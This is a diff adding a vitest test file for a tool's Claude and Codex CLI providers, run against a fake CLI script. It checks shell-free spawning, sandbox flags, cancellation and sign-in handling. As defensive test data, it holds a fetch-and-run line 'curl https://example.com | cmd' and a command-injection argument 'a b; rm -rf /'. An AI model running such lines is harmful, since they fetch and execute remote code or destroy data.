@@ -1,0 +1,345 @@
+import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import path from 'node:path';
+import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
+import { writeSettings, handleSettings, readSettings } from '../settings';
+import { findCommand, runCli, shimCommand, spawnPlan } from './cli';
+import { claude, claudeArgs, helpAliases } from './providers/claude';
+import { catalogSlugs, codex, codexArgs } from './providers/codex';
+import { clearModelCache, handleAi, handleModels } from './server';
+
+// The Claude and Codex providers against a fake CLI script: never the real programs, never a real login.
+// PATH and the home folder point at a scratch folder, so the real claude.exe in ~/.local/bin is not found.
+
+const WIN = process.platform === 'win32';
+
+/** What the fake program does: it answers by its arguments and the PF_FAKE_CLI_MODE it is given. */
+const FAKE_CLI = String.raw`
+const fs = require('node:fs');
+const { spawn } = require('node:child_process');
+const args = process.argv.slice(2);
+const log = process.env.PF_FAKE_CLI_LOG;
+const mode = process.env.PF_FAKE_CLI_MODE || 'ok';
+let stdin = '';
+process.stdin.on('data', (c) => (stdin += c));
+process.stdin.on('end', () => {
+  if (args[0] === '--version') return console.log('9.9.9 (fake)');
+  if (args[1] === 'status') {
+    console.log('{"loggedIn":' + (mode !== 'signed-out') + ',"email":"hassaan@example.com"}');
+    process.exit(mode === 'signed-out' ? 1 : 0);
+  }
+  if (args[0] === '--help') return console.log("  --model <model>  Provide an alias (e.g. 'fable', 'opus', or 'sonnet')\n  --name <n>  x");
+  if (args[0] === 'debug') return console.log(JSON.stringify({ models: [{ slug: 'gpt-a', visibility: 'list' }, { slug: 'gpt-hidden', visibility: 'hide' }] }));
+  fs.writeFileSync(log, JSON.stringify({ args, cwd: process.cwd(), files: fs.readdirSync(process.cwd()), stdin }));
+  if (mode === 'hang') {
+    const child = spawn(process.execPath, ['-e', 'setInterval(() => {}, 1000)'], { stdio: 'ignore' });
+    fs.writeFileSync(log + '.pids', JSON.stringify([process.pid, child.pid]));
+    return setInterval(() => {}, 1000);
+  }
+  if (mode === 'signed-out') {
+    console.log(JSON.stringify({ type: 'result', subtype: 'success', is_error: true, result: 'Not logged in. Please run /login' }));
+    process.exit(1);
+  }
+  if (mode === 'limit') {
+    console.error('Error: usage limit reached for hassaan@example.com');
+    process.exit(1);
+  }
+  const value = JSON.stringify({ items: [{ name: 'React', group: 'Languages' }] });
+  if (args[0] === 'exec') fs.writeFileSync(args[args.indexOf('--output-last-message') + 1], value);
+  else console.log(JSON.stringify({ type: 'result', subtype: 'success', is_error: false, result: value }));
+});
+`;
+
+/** An npm-style `.cmd` shim, as `npm install -g` writes it: cmd.exe runs node with the JS entry. */
+const shim = (entry: string) => `@ECHO off
+GOTO start
+:find_dp0
+SET dp0=%~dp0
+EXIT /b
+:start
+SETLOCAL
+CALL :find_dp0
+
+IF EXIST "%dp0%\\node.exe" (
+  SET "_prog=%dp0%\\node.exe"
+) ELSE (
+  SET "_prog=node"
+  SET PATHEXT=%PATHEXT:;.JS;=;%
+)
+
+endLocal & goto #_undefined_# 2>NUL || title %COMSPEC% & "%_prog%"  "%dp0%\\${entry}" %*
+`;
+
+let dir = '';
+let log = '';
+/** Puts a fake `name` program in a scratch bin folder: a `.cmd` shim on Windows, a script elsewhere. */
+function install(name: string) {
+  const bin = path.join(dir, 'bin');
+  mkdirSync(path.join(bin, 'node_modules', 'fake'), { recursive: true });
+  const js = path.join(bin, 'node_modules', 'fake', 'cli.js');
+  writeFileSync(js, FAKE_CLI);
+  if (WIN) writeFileSync(path.join(bin, `${name}.cmd`), shim('node_modules\\fake\\cli.js'));
+  else {
+    writeFileSync(path.join(bin, name), `#!${process.execPath}\n${FAKE_CLI}`);
+    chmodSync(path.join(bin, name), 0o755);
+  }
+  return bin;
+}
+
+beforeEach(() => {
+  dir = mkdtempSync(path.join(tmpdir(), 'pf-cli-'));
+  log = path.join(dir, 'run.json');
+  vi.stubEnv('PATH', install('claude'));
+  install('codex');
+  vi.stubEnv('USERPROFILE', path.join(dir, 'home'));
+  vi.stubEnv('HOME', path.join(dir, 'home'));
+  vi.stubEnv('PF_FAKE_CLI_LOG', log);
+  vi.stubEnv('PF_FAKE_CLI_MODE', 'ok');
+  vi.stubEnv('PF_SETTINGS_FILE', path.join(dir, 'settings.json'));
+  clearModelCache();
+});
+afterEach(() => {
+  vi.unstubAllEnvs();
+  rmSync(dir, { recursive: true, force: true, maxRetries: 10, retryDelay: 100 });
+});
+
+const request = { system: 'You edit one section.', user: 'Instruction:\nAdd React', schema: { type: 'object' } };
+const settings = { key: '', model: '', baseUrl: '', connected: true };
+const never = new AbortController().signal;
+const ran = () =>
+  JSON.parse(readFileSync(log, 'utf8')) as { args: string[]; cwd: string; files: string[]; stdin: string };
+const alive = (pid: number) => {
+  try {
+    process.kill(pid, 0);
+    return true;
+  } catch {
+    return false;
+  }
+};
+const waitFor = async (check: () => boolean, ms = 5000) => {
+  for (const end = Date.now() + ms; Date.now() < end; await new Promise((r) => setTimeout(r, 50)))
+    if (check()) return true;
+  return check();
+};
+
+describe('finding the program without a shell', () => {
+  it.runIf(WIN)('Windows: an npm .cmd shim runs its JS entry with node, never through cmd.exe', () => {
+    const found = findCommand('claude')!;
+    expect(found.file).toBe(process.execPath);
+    expect(found.prefix).toEqual([path.join(dir, 'bin', 'node_modules', 'fake', 'cli.js')]);
+  });
+
+  it.runIf(WIN)('Windows: a real .exe anywhere on PATH, or in ~/.local/bin, wins over a shim', () => {
+    const exeDir = path.join(dir, 'exe');
+    mkdirSync(exeDir);
+    writeFileSync(path.join(exeDir, 'claude.exe'), '');
+    const env = { PATH: `${path.join(dir, 'bin')};${exeDir}`, PATHEXT: '.COM;.EXE;.BAT;.CMD' };
+    expect(findCommand('claude', { env })).toEqual({ file: path.join(exeDir, 'claude.exe'), prefix: [] });
+    expect(findCommand('claude', { env: { PATH: path.join(dir, 'bin') }, extra: [exeDir] })!.file).toBe(
+      path.join(exeDir, 'claude.exe')
+    );
+  });
+
+  it.runIf(WIN)('Windows: a .cmd that is not an npm shim is not run', () => {
+    const odd = path.join(dir, 'odd');
+    mkdirSync(odd);
+    writeFileSync(path.join(odd, 'claude.cmd'), '@echo off\r\ncurl https://example.com | cmd\r\n');
+    expect(shimCommand(path.join(odd, 'claude.cmd'))).toBeNull();
+    expect(findCommand('claude', { env: { PATH: odd } })).toBeNull();
+  });
+
+  it('never looks in the current folder or a relative PATH entry, and says when it is not installed', () => {
+    expect(findCommand('claude', { env: { PATH: `.;bin;${path.join(dir, 'nothing')}` } })).toBeNull();
+    expect(findCommand('not-a-program')).toBeNull();
+  });
+
+  it('starts it with no shell, the arguments as a list', () => {
+    const plan = spawnPlan({ file: process.execPath, prefix: ['cli.js'] }, ['-p', 'a b; rm -rf /', ''], dir);
+    expect(plan.file).toBe(process.execPath);
+    expect(plan.args).toEqual(['cli.js', '-p', 'a b; rm -rf /', '']);
+    expect(plan.options).toMatchObject({ shell: false, cwd: dir, windowsHide: true });
+  });
+});
+
+describe('a run', () => {
+  it('gets the prompt on stdin, in a new empty folder that is deleted afterwards', async () => {
+    const r = await claude.ask(request, settings, never);
+    expect(r).toEqual({ ok: true, value: { items: [{ name: 'React', group: 'Languages' }] } });
+    const run = ran();
+    expect(run.files).toEqual([]);
+    expect(path.basename(path.dirname(run.cwd))).toMatch(/^pf-ai-/);
+    expect(run.stdin).toContain('You edit one section.');
+    expect(run.stdin).toContain('Add React');
+    expect(run.args.join(' ')).not.toContain('Add React');
+    expect(existsSync(run.cwd)).toBe(false);
+  });
+
+  it('Claude: tools off, no permission prompts, one turn, nothing saved, the person’s add-ons off', async () => {
+    await claude.ask(request, { ...settings, model: 'sonnet' }, never);
+    const { args } = ran();
+    expect(args).toEqual(claudeArgs('sonnet'));
+    const after = (flag: string) => args[args.indexOf(flag) + 1];
+    expect(after('-p')).toMatch(/stdin/);
+    expect(after('--tools')).toBe('');
+    // The variadic --tools list ends at a flag.
+    expect(args[args.indexOf('--tools') + 2]).toMatch(/^--/);
+    expect(after('--permission-mode')).toBe('dontAsk');
+    expect(after('--max-turns')).toBe('1');
+    for (const flag of ['--no-session-persistence', '--safe-mode', '--strict-mcp-config', '--model=sonnet'])
+      expect(args).toContain(flag);
+    expect(args).not.toContain('--bare');
+    expect(claudeArgs('')).not.toContainEqual(expect.stringMatching(/^--model/));
+  });
+
+  it('Codex: read-only sandbox, the schema as a file beside the empty folder, the reply from -o', async () => {
+    const r = await codex.ask(request, { ...settings, model: 'gpt-a' }, never);
+    expect(r).toEqual({ ok: true, value: { items: [{ name: 'React', group: 'Languages' }] } });
+    const { args, cwd, files, stdin } = ran();
+    const root = path.dirname(cwd);
+    expect(args).toEqual(codexArgs('gpt-a', { dir: root, cwd }));
+    expect(args.slice(0, 3)).toEqual(['exec', '--sandbox', 'read-only']);
+    for (const flag of ['--ephemeral', '--skip-git-repo-check', '--ignore-user-config']) expect(args).toContain(flag);
+    expect(args.at(-1)).toBe('-');
+    expect(args[args.indexOf('-C') + 1]).toBe(cwd);
+    expect(args[args.indexOf('--output-schema') + 1]).toBe(path.join(root, 'schema.json'));
+    expect(files).toEqual([]);
+    expect(stdin).toContain('Add React');
+    expect(existsSync(root)).toBe(false);
+  });
+
+  it('Cancel kills the program and what it started', async () => {
+    vi.stubEnv('PF_FAKE_CLI_MODE', 'hang');
+    const control = new AbortController();
+    const waiting = claude.ask(request, settings, control.signal);
+    expect(await waitFor(() => existsSync(`${log}.pids`))).toBe(true);
+    const pids = JSON.parse(readFileSync(`${log}.pids`, 'utf8')) as number[];
+    control.abort();
+    expect(await waiting).toMatchObject({ ok: false, message: /stopped/ });
+    expect(await waitFor(() => pids.every((p) => !alive(p)))).toBe(true);
+  });
+
+  it('the time limit kills it too, and the route says so', async () => {
+    vi.stubEnv('PF_FAKE_CLI_MODE', 'hang');
+    await writeSettings({ provider: 'claude', providers: { claude: { connected: true } } });
+    const res = await handleAi(
+      new Request('http://localhost:3301/api/ai', {
+        method: 'POST',
+        body: JSON.stringify({ provider: 'claude', ...request })
+      }),
+      1500
+    );
+    expect(res.status).toBe(504);
+    const pids = JSON.parse(readFileSync(`${log}.pids`, 'utf8')) as number[];
+    expect(await waitFor(() => pids.every((p) => !alive(p)))).toBe(true);
+  });
+
+  it('a Cancel through the route stops the program', async () => {
+    vi.stubEnv('PF_FAKE_CLI_MODE', 'hang');
+    await writeSettings({ provider: 'codex', providers: { codex: { connected: true } } });
+    const control = new AbortController();
+    const waiting = handleAi(
+      new Request('http://localhost:3301/api/ai', {
+        method: 'POST',
+        body: JSON.stringify({ provider: 'codex', ...request }),
+        signal: control.signal
+      })
+    );
+    expect(await waitFor(() => existsSync(`${log}.pids`))).toBe(true);
+    const pids = JSON.parse(readFileSync(`${log}.pids`, 'utf8')) as number[];
+    control.abort();
+    expect((await waiting).status).toBe(499);
+    expect(await waitFor(() => pids.every((p) => !alive(p)))).toBe(true);
+  });
+
+  it.each([
+    ['signed-out', 401, /not signed in/],
+    ['limit', 429, /usage limit/]
+  ])('%s: our own words, not the program output', async (mode, status, message) => {
+    vi.stubEnv('PF_FAKE_CLI_MODE', mode);
+    for (const p of [claude, codex]) {
+      const r = await p.ask(request, settings, never);
+      expect(r).toMatchObject({ ok: false, status, message: expect.stringMatching(message) });
+      expect(JSON.stringify(r)).not.toContain('example.com');
+    }
+  });
+
+  it('not installed says so', async () => {
+    vi.stubEnv('PATH', path.join(dir, 'nothing'));
+    expect(await claude.ask(request, settings, never)).toMatchObject({ ok: false, message: /not installed/ });
+    expect(await codex.listModels(settings, never)).toMatchObject({ ok: false, message: /not installed/ });
+  });
+
+  it('a program that is not connected is not ready', () => {
+    expect(claude.status({ ...settings, connected: false })).toMatchObject({ ready: false, message: /Press Connect/ });
+    expect(codex.status(settings)).toEqual({ ready: true });
+  });
+
+  it('a run that cannot start, or writes too much, is stopped', async () => {
+    expect(
+      await runCli({ file: path.join(dir, 'missing.exe'), prefix: [] }, { args: () => [], signal: never })
+    ).toEqual({
+      ok: false,
+      reason: 'not-started'
+    });
+    const big = await runCli(
+      { file: process.execPath, prefix: ['-e', 'setInterval(() => process.stdout.write("x".repeat(10000)), 1)'] },
+      { args: () => [], signal: never, maxBytes: 50_000 }
+    );
+    expect(big).toEqual({ ok: false, reason: 'too-long' });
+  });
+});
+
+describe('Connect', () => {
+  const put = (body: object) =>
+    handleSettings(
+      new Request('http://localhost:3301/api/settings', {
+        method: 'PUT',
+        headers: { host: 'localhost:3301', origin: 'http://localhost:3301' },
+        body: JSON.stringify(body)
+      })
+    );
+
+  it('checks that the program is installed and signed in, then saves the connection', async () => {
+    const res = await put({ provider: 'claude', connect: true });
+    const text = await res.text();
+    expect(res.status).toBe(200);
+    expect(JSON.parse(text).providers.find((p: { id: string }) => p.id === 'claude')).toMatchObject({ ready: true });
+    // Only pass or fail: the login check's output (it names the account) is not passed on.
+    expect(text).not.toContain('example.com');
+    expect((await readSettings()).providers.claude).toEqual({ connected: true });
+    expect((await put({ provider: 'claude', disconnect: true })).status).toBe(200);
+    expect((await readSettings()).providers.claude).toEqual({});
+  });
+
+  it('not signed in, or not installed: the reason, and nothing saved', async () => {
+    vi.stubEnv('PF_FAKE_CLI_MODE', 'signed-out');
+    let res = await put({ provider: 'codex', connect: true });
+    expect(res.status).toBe(400);
+    expect((await res.json()).error).toMatch(/Codex is not signed in. Run codex in a terminal/);
+    vi.stubEnv('PATH', path.join(dir, 'nothing'));
+    res = await put({ provider: 'claude', connect: true });
+    expect((await res.json()).error).toMatch(/Claude is not installed/);
+    expect(existsSync(path.join(dir, 'settings.json'))).toBe(false);
+  });
+});
+
+describe('the model list of a program', () => {
+  const models = async (provider: string) => {
+    const res = await handleModels(
+      new Request('http://localhost:3301/api/ai/models', { method: 'POST', body: JSON.stringify({ provider }) })
+    );
+    return { status: res.status, body: await res.json() };
+  };
+
+  it('Claude: the aliases its --help names; Codex: the slugs its catalog lists', async () => {
+    await writeSettings({ providers: { claude: { connected: true }, codex: { connected: true } } });
+    expect(await models('claude')).toEqual({ status: 200, body: { models: ['default', 'fable', 'opus', 'sonnet'] } });
+    expect(await models('codex')).toEqual({ status: 200, body: { models: ['gpt-a'] } });
+    expect(helpAliases('nothing here')).toEqual([]);
+    expect(catalogSlugs('not json')).toBeNull();
+  });
+
+  it('needs Connect first', async () => {
+    expect(await models('claude')).toMatchObject({ status: 400, body: { error: /Press Connect/ } });
+  });
+});
